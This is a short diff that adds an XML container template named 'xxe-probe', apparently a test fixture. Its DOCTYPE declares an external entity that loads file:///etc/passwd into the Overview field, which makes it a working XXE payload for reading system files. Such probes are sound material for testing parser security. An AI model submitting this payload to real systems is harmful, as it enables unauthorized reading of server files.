@@ -1,0 +1,8 @@
+<?xml version="1.0"?>
+<!DOCTYPE Container [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<Container version="2">
+  <Name>xxe-probe</Name>
+  <Overview>&xxe;</Overview>
+</Container>
